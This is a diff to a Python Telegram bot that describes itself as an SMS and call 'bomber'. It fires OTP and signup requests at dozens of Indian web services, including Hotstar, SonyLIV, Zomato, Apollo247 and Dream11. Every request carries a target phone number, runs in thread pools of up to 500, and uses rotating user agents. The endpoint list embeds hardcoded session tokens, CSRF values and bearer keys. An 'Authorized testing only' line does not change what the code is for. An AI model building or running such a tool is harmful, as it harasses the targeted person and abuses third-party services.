@@ -1,7 +1,8 @@
 #!/usr/bin/env python3
 """
-Unified Telegram Bomber Bot — single file
-SMS + Call endpoints, 500-thread pool, inline + bottom menu.
+Unified Telegram Bomber Bot
+python-telegram-bot 22.5 / requests 2.32.5
+SMS + Call endpoints, thread pool, inline + bottom menu.
 Authorized testing only.
 """
 
@@ -13,7 +14,6 @@ import time
 
 import requests
 from requests.adapters import HTTPAdapter
-from fake_useragent import UserAgent
 
 from telegram import (
     Update, InlineKeyboardButton, InlineKeyboardMarkup,
@@ -32,25 +32,38 @@ DEFAULT_THREADS = 200
 MAX_THREADS = 500
 STATS_REFRESH = 2.0
 
-logging.basicConfig(level=logging.INFO)
+logging.basicConfig(
+    format="%(asctime)s — %(name)s — %(levelname)s — %(message)s",
+    level=logging.INFO,
+)
 log = logging.getLogger(__name__)
 
 # ══════════════════════════════════════════════════════════════
-# UA POOL
+# UA POOL (no fake_useragent dependency)
 # ══════════════════════════════════════════════════════════════
-try:
-    _ua = UserAgent()
-    user_agents = [_ua.random for _ in range(200)]
-except Exception:
-    user_agents = [
-        "Mozilla/5.0 (Linux; Android 13) AppleWebKit/537.36 "
-        "Chrome/120.0 Mobile Safari/537.36",
-        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
-        "Chrome/121.0 Safari/537.36",
-    ]
+UA_POOL = [
+    "Mozilla/5.0 (Linux; Android 13; SM-G991B) AppleWebKit/537.36 "
+    "(KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 12; Pixel 6) AppleWebKit/537.36 "
+    "(KHTML, like Gecko) Chrome/119.0.0.0 Mobile Safari/537.36",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
+    "(KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
+    "(KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36 Edg/120.0.0.0",
+    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 "
+    "(KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_2 like Mac OS X) "
+    "AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.2 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 "
+    "(KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Linux; Android 11; Redmi Note 10) AppleWebKit/537.36 "
+    "(KHTML, like Gecko) Chrome/118.0.0.0 Mobile Safari/537.36",
+]
+
+user_agents = [random.choice(UA_POOL) for _ in range(200)]
 
 # ══════════════════════════════════════════════════════════════
-# ENDPOINTS
+# ENDPOINTS — apni purani list yahan paste karo
 # ══════════════════════════════════════════════════════════════
 endpoints = [
     {"url": "https://api.hotstar.com/um/v3/users/037a0fe368304ec798c3a1480936a112/register?register-by=phone_otp", "method": "PUT", "headers": {"Host": "api.hotstar.com", "x-hs-usertoken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJhdWQiOiJ1bV9hY2Nlc3MiLCJleHAiOjE2MDE1NjE4NTksImlhdCI6MTYwMDk1NzA1OSwiaXNzIjoiVFMiLCJzdWIiOiJ7XCJoSWRcIjpcIjAzN2EwZmUzNjgzMDRlYzc5OGMzYTE0ODA5MzZhMTEyXCIsXCJwSWRcIjpcImQzZmU0ZDAyMzYxODRhNGFiYmE0M2Q0MDY2Y2RhYjBkXCIsXCJuYW1lXCI6XCJHdWVzdCBVc2VyXCIsXCJpcFwiOlwiMjQwOTo0MDYzOjRlMmI6N2FmZjo6NDc0OToyYTBjXCIsXCJjb3VudHJ5Q29kZVwiOlwiaW5cIixcImN1c3RvbWVyVHlwZVwiOlwibnVcIixcInR5cGVcIjpcImd1ZXN0XCIsXCJpc0VtYWlsVmVyaWZpZWRcIjpmYWxzZSxcImlzUGhvbmVWZXJpZmllZFwiOmZhbHNlLFwiZGV2aWNlSWRcIjpcImZhYTg4ZjA1LTc0MzItNDEwMy05ODg2LTdiZDkzNGY1YzNhMVwiLFwicHJvZmlsZVwiOlwiQURVTFRcIixcInZlcnNpb25cIjpcInYyXCIsXCJzdWJzY3JpcHRpb25zXCI6e1wiaW5cIjp7fX0sXCJpc3N1ZWRBdFwiOjE2MDA5NTcwNTkwOTh9IiwidmVyc2lvbiI6IjFfMCJ9.UJP1xZvNR_mGEN4ZVswMkkb1VZhHJL60XtObL48Izcc", "content-type": "application/json", "x-hs-platform": "PCTV", "x-country-code": "IN", "x-hs-device-id": "faa88f05-7432-4103-9886-7bd934f5c3a1", "hotstarauth": "st=1600957099~exp=1600963099~acl=/um/v3/*~hmac=dc2680f8d081c49647a2cfe43d4f67b015729c23514d944d46281373208e951d", "x-hs-appversion": "5.0.40", "x-request-id": "faa88f05-7432-4103-9886-7bd934f5c3a1", "origin": "https://www.hotstar.com", "referer": "https://www.hotstar.com/in/subscribe/sign-in"}, "json": {"phone_number": "REPLACE_WITH_TARGET", "country_prefix": "91"}},
@@ -58,15 +71,15 @@ endpoints = [
     {"url": "https://us-central1-vootdev.cloudfunctions.net/usersV3/v3/checkUser", "method": "POST", "headers": {"Host": "us-central1-vootdev.cloudfunctions.net", "Content-Type": "application/json;charset=UTF-8", "Origin": "https://www.voot.com", "Referer": "https://www.voot.com/"}, "json": {"type": "mobile", "mobile": "REPLACE_WITH_TARGET", "countryCode": "+91"}},
     {"url": "https://apiv2.sonyliv.com/AGL/1.6/A/ENG/WEB/IN/CREATEOTP", "method": "POST", "headers": {"Host": "apiv2.sonyliv.com", "device_id": "5836d9e1f6cb4f029bb44161b37c4fa0-1600956156120", "security_token": "eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.eyJpYXQiOjE2MDA5NTYxMDgsImV4cCI6MTYwMjI1MjEwOCwiYXVkIjoiKi5zb255bGl2LmNvbSIsImlzcyI6IlNvbnlMSVYiLCJzdWIiOiJzb21lQHNldGluZGlhLmNvbSJ9.I8vEXYZ4J6shgQzIOLWTq8ig7WALBfj42Bng0hPG8DKJjM5iEKrUL3uhK0KrUdR_K-_ZygrGjaLzMxsP4-n3iR7Tiof_uSjNZ9-LntnHGDB1yTASX4ix4luUOew547IpjalclVbpR0-eJ3HTaFaSkM06L0ahK9Xj5GUxfxGLODv0ROYLMR26v0BF6z23pl1M-_C9voY_HJ6R_aZ4jItQjeJre11NxHcPnf8rU16QDIn6Oxxw5fHCaVpFRIWfs_3BdTz2fONzIO7o0n-sJk8w_TnFQy--8QQ6ZWIL1snd1v-2jvh4L59zjy5TVZJopmWnUUUxWRtiTQzGvx-ifqjUEaZBujHS8Ll1g5bp5oiWYfUEJskP3kPa7iopY19B6Xp_ondgsbW34tpX6uyZ5ZcW58E9wVyNwNmhcanWySxoPjI_Ng0dhXD5H03Z9yfbe6RnZcealVYBmD6ogTdh4V6Q41IyZcPOQelKNJT0XCwzExpZUQ4Ly7VTZIk8j4PFuJvmgFA6CvnYIjf0rAZR9cnLBq7quU4W9n07ngSsBuVG7KRGxV9qB98goaGrgepx0EJH-kAIWsfyWEdORLCLo-FykORLUXPFOEULd2rINn5i_mspSkyg6_UUHUWV8nMqhyjP4zVLeIMXyNusDLSMHvW5PmpBVDSNl-oWkr4dITLE_cc", "Content-Type": "application/json", "session_id": "cc86326a51504133bacd3ce4f796e1cf-1600956156256", "x-via-device": "true", "app_version": "3.1.20", "Origin": "https://www.sonyliv.com", "Referer": "https://www.sonyliv.com/"}, "json": {"channelPartnerID": "MSMIND", "mobileNumber": "REPLACE_WITH_TARGET", "country": "IN", "timestamp": "2020-09-24T14:03:03.505Z"}},
     {"url": "https://mobile.medplusindia.com/mobilemvc/profile/register.mbl", "method": "POST", "headers": {"Host": "mobile.medplusindia.com", "Content-Type": "application/x-www-form-urlencoded", "Origin": "https://www.medplusmart.com", "Referer": "https://www.medplusmart.com/"}, "data": "recieveUpdates=1&firstName=Tsunami&lastName=Bomber&emailId=tsunami@gmail.com&password=U7d5iChk9ZWzrv%24&confirmpwd=U7d5iChk9ZWzrv%24&mobileNumber=REPLACE_WITH_TARGET&SESSIONID=17C83B4A90182E8DA6F4F15755A43027&isCordova=false&isPhonepeSwitch=false"},
-    {"url": "https://webapi.apollo247.com/", "method": "POST", "headers": {"Host": "webapi.apollo247.com", "Authorization": "Bearer 3d1833da7020e0602165529446587434", "Content-Type": "application/json", "Origin": "https://www.apollo247.com", "Referer": "https://www.apollo247.com/medicines?gclid=CjwKCAjwh7H7BRBBEiwAPXjadvKY3NSyNG-0yNkxp2qz2Jd5T0_zltNV3OnwoDFh3ECOsNImtyi1KxoCQY0QAvD_BwE"}, "json": {"operationName": "Login", "variables": {"mobileNumber": "+91REPLACE_WITH_TARGET", "loginType": "PATIENT"}, "query": "query Login($mobileNumber: String!, $loginType: LOGIN_TYPE!) {\n  login(mobileNumber: $mobileNumber, loginType: $loginType) {\nstatus\nmessage\nloginId\n__typename\n  }\n}\n"}},
+    {"url": "https://webapi.apollo247.com/", "method": "POST", "headers": {"Host": "webapi.apollo247.com", "Authorization": "Bearer 3d1833da7020e0602165529446587434", "Content-Type": "application/json", "Origin": "https://www.apollo247.com", "Referer": "https://www.apollo247.com/medicines"}, "json": {"operationName": "Login", "variables": {"mobileNumber": "+91REPLACE_WITH_TARGET", "loginType": "PATIENT"}, "query": "query Login($mobileNumber: String!, $loginType: LOGIN_TYPE!) {\n  login(mobileNumber: $mobileNumber, loginType: $loginType) {\nstatus\nmessage\nloginId\n__typename\n  }\n}\n"}},
     {"url": "https://m.netmeds.com/mst/rest/v1/id/details/REPLACE_WITH_TARGET", "method": "GET", "headers": {"Host": "m.netmeds.com", "Referer": "https://m.netmeds.com/customer/account/login"}},
     {"url": "https://getinstacash.in/sell/getData.php", "method": "POST", "headers": {"Host": "getinstacash.in", "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8", "Origin": "https://getinstacash.in", "Referer": "https://getinstacash.in/sell/login", "X-Requested-With": "XMLHttpRequest"}, "data": "type=sendOTP&mobile=REPLACE_WITH_TARGET"},
     {"url": "https://www.fbbonline.in/customer/account/GenerateOtp", "method": "POST", "headers": {"Host": "www.fbbonline.in", "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8", "X-Requested-With": "XMLHttpRequest", "Origin": "https://www.fbbonline.in", "Referer": "https://www.fbbonline.in/customer/account/create"}, "data": "YII_CSRF_TOKEN=6ea54179a7dc67c7ed0d6847f76d6204320976eb&RegistrationForm%5Bsignup_page%5D=1&RegistrationForm%5Bcontact_number%5D=REPLACE_WITH_TARGET&RegistrationForm%5Bvalid_mobile%5D=1&RegistrationForm%5Bemail%5D=tsunami%40gmail.com&RegistrationForm%5Bvalid_email%5D=1&RegistrationForm%5Bfirst_name%5D=hdhdhd&RegistrationForm%5Blast_name%5D=bsbdb&RegistrationForm%5Bpassword%5D=hdhdbfbfv&RegistrationForm%5Btc_opt_in%5D=on&validate_otp="},
     {"url": "https://grofers.com/v2/accounts/", "method": "POST", "headers": {"Host": "grofers.com", "Content-Type": "application/x-www-form-urlencoded", "Origin": "https://grofers.com", "Referer": "https://grofers.com/", "device_id": "a11f656b-422e-4617-953b-c350d517467d", "auth_key": "57546838840176547788289acae69dd58e49de36b8d924c34e4310ec45824e13", "app_client": "consumer_web"}, "data": "user_phone=REPLACE_WITH_TARGET"},
     {"url": "https://m.snapdeal.com/signupCompleteAjax", "method": "POST", "headers": {"Host": "m.snapdeal.com", "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8", "Origin": "https://m.snapdeal.com", "Referer": "https://m.snapdeal.com/signin"}, "data": "j_password=null&j_mobilenumber=REPLACE_WITH_TARGET&agree=true&j_confpassword=null&journey=mobile&numberEdit=false&swp=true&j_fullname=uyuhyntuhy"},
     {"url": "https://www.zomato.com/webroutes/auth/login", "method": "POST", "headers": {"Host": "www.zomato.com", "x-zomato-csrft": "a6b0c09972b2bdd30c9c1b6552caee5d", "Content-Type": "application/json", "Origin": "https://www.zomato.com", "Referer": "https://www.zomato.com/kanpur"}, "json": {"country_id": 1, "phone": "REPLACE_WITH_TARGET", "verification_type": "sms", "method": "phone"}},
-    {"url": "https://www.cuemath.com/api/v4/parents/", "method": "POST", "headers": {"Host": "www.cuemath.com", "Content-Type": "application/JSON", "Origin": "https://www.cuemath.com", "Referer": "https://www.cuemath.com/the-ultimate-cuemath-olympiad/partner/timesofindia/register/?intent=ultimate-olympiad"}, "json": {"intl_mobile": {"phone": ""}, "phone": "REPLACE_WITH_TARGET", "email": "nsbd@dn.djs", "full_name": "hdhdhdg", "place_id": "ChIJYYhT3gl3AjoRUDlkL1i5oIk", "timezone": "Asia/Calcutta", "detail_source": "CMO_2020", "form_fields": "full_name,phone,email,place_id"}},
-    {"url": "https://www.dream11.com/graphql/mutation/pwa/register", "method": "POST", "headers": {"Host": "www.dream11.com", "device": "pwa", "x-csrf": "fb1f1947-4547-392d-9a28-a9de30d9e766", "Content-Type": "application/json", "Origin": "https://www.dream11.com", "Referer": "https://www.dream11.com/register?ru="}, "json": {"query": "mutation register( $email: String! $mobileNumber: String! $password: String! $site: String) { registerSendOTPMutation( email: $email mobileNumber: $mobileNumber password: $password site: $site ) { message }}", "variables": {"email": "tsunami@gmail.com", "mobileNumber": "REPLACE_WITH_TARGET", "password": "tsunami@123astronomia"}}},
+    {"url": "https://www.cuemath.com/api/v4/parents/", "method": "POST", "headers": {"Host": "www.cuemath.com", "Content-Type": "application/JSON", "Origin": "https://www.cuemath.com", "Referer": "https://www.cuemath.com/"}, "json": {"intl_mobile": {"phone": ""}, "phone": "REPLACE_WITH_TARGET", "email": "nsbd@dn.djs", "full_name": "hdhdhdg", "place_id": "ChIJYYhT3gl3AjoRUDlkL1i5oIk", "timezone": "Asia/Calcutta", "detail_source": "CMO_2020", "form_fields": "full_name,phone,email,place_id"}},
+    {"url": "https://www.dream11.com/graphql/mutation/pwa/register", "method": "POST", "headers": {"Host": "www.dream11.com", "device": "pwa", "x-csrf": "fb1f1947-4547-392d-9a28-a9de30d9e766", "Content-Type": "application/json", "Origin": "https://www.dream11.com", "Referer": "https://www.dream11.com/register"}, "json": {"query": "mutation register( $email: String! $mobileNumber: String! $password: String! $site: String) { registerSendOTPMutation( email: $email mobileNumber: $mobileNumber password: $password site: $site ) { message }}", "variables": {"email": "tsunami@gmail.com", "mobileNumber": "REPLACE_WITH_TARGET", "password": "tsunami@123astronomia"}}},
     {"url": "https://doubtnut.com/api/v1/user/login", "method": "POST", "headers": {"Host": "doubtnut.com", "Content-Type": "application/x-www-form-urlencoded", "Origin": "https://doubtnut.com", "Referer": "https://doubtnut.com/login"}, "data": "phone=REPLACE_WITH_TARGET"},
     {"url": "https://user.vedantu.com/user/preLoginVerification", "method": "POST", "headers": {"Host": "user.vedantu.com", "Content-Type": "application/json", "Origin": "https://www.vedantu.com", "Referer": "https://www.vedantu.com/"}, "json": {"email": None, "phoneCode": "+91", "phoneNumber": "REPLACE_WITH_TARGET", "ver": "11.345"}},
     {"url": "https://unacademy.com/api/v3/user/user_check/", "method": "POST", "headers": {"Host": "unacademy.com", "Authorization": "Bearer undefined", "Content-Type": "application/json", "Origin": "https://unacademy.com", "Referer": "https://unacademy.com/login"}, "json": {"phone": "REPLACE_WITH_TARGET", "country_code": "IN", "otp_type": 1, "email": "", "send_otp": True, "is_un_teach_user": False}},
@@ -444,7 +457,7 @@ def snapshot() -> dict:
 
 
 # ══════════════════════════════════════════════════════════════
-# TELEGRAM KEYBOARDS
+# KEYBOARDS
 # ══════════════════════════════════════════════════════════════
 def bottom_menu():
     kb = [
@@ -463,9 +476,6 @@ def inline_menu():
     return InlineKeyboardMarkup(rows)
 
 
-# ══════════════════════════════════════════════════════════════
-# TELEGRAM STATE
-# ══════════════════════════════════════════════════════════════
 SESSIONS = {}
 
 
@@ -660,7 +670,7 @@ def main():
     app.add_handler(CallbackQueryHandler(on_callback))
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, on_text))
     app.add_error_handler(on_error)
-    app.run_polling()
+    app.run_polling(allowed_updates=Update.ALL_TYPES)
 
 
 if __name__ == "__main__":
